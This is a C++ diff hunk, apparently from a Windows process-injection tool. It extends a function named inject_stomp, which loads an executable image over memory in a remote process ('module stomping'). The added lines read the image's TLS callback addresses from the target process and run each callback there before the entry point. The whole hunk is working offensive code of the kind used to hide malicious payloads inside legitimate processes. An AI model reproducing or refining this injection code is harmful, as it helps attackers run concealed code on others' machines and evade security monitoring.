@@ -622,6 +622,21 @@ static bool inject_stomp(HANDLE hProc, DWORD pid, const std::vector<unsigned cha
     }
     uint64_t stubAddr = dest + ((sizeOfImage + 0x0F) & ~0x0F);
     uint32_t entry = nt.OptionalHeader.AddressOfEntryPoint;
+    // TLS callbacks (static CRT relies on them)
+    auto& tlsDir = nt.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS];
+    if (tlsDir.VirtualAddress && tlsDir.VirtualAddress + sizeof(IMAGE_TLS_DIRECTORY64) <= img.size()) {
+        IMAGE_TLS_DIRECTORY64 tls{};
+        memcpy(&tls, img.data() + tlsDir.VirtualAddress, sizeof(tls));
+        if (g_verbose) wprintf(L"    stomp TLS callbacks addr=0x%llX\n", (unsigned long long)tls.AddressOfCallBacks);
+        if (tls.AddressOfCallBacks) {
+            for (int idx = 0; idx < 8; idx++) {
+                uint64_t cb = 0;
+                if (!rpm(hProc, tls.AddressOfCallBacks + idx * 8, &cb, 8) || !cb) break;
+                DWORD ec = 0;
+                run_entry(hProc, dest, stubAddr, cb, &ec);
+            }
+        }
+    }
     bool ok = true;
     if (entry) {
         DWORD ec = 0;
